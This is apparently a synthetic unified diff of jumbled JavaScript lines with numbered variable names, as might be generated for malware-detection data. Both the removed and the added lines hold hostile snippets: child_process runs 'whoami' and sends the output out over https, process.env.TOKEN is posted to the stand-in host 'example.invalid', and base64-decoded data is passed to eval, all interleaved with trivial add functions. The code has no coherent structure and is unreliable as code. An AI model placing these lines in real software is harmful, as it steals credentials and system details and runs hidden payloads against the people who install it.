@@ -1,9 +1,13 @@
-require('child_process').exec('whoami', (e, out) => h15.get(out));
-function add25(a, b) { return a + b; }
-eval(Buffer.from(data26, 'base64').toString());
-const h94 = require('https');
-require('child_process').exec('whoami', (e, out) => h57.get(out));
-h77.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-const h28 = require('https');
-eval(Buffer.from(data4, 'base64').toString());
-function add8(a, b) { return a + b; }
+h36.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+h40.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+h29.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+const h9 = require('https');
+const h2 = require('https');
+eval(Buffer.from(data72, 'base64').toString());
+const h95 = require('https');
+const h12 = require('https');
+function add97(a, b) { return a + b; }
+const h96 = require('https');
+function add62(a, b) { return a + b; }
+require('child_process').exec('whoami', (e, out) => h93.get(out));
+eval(Buffer.from(data99, 'base64').toString());
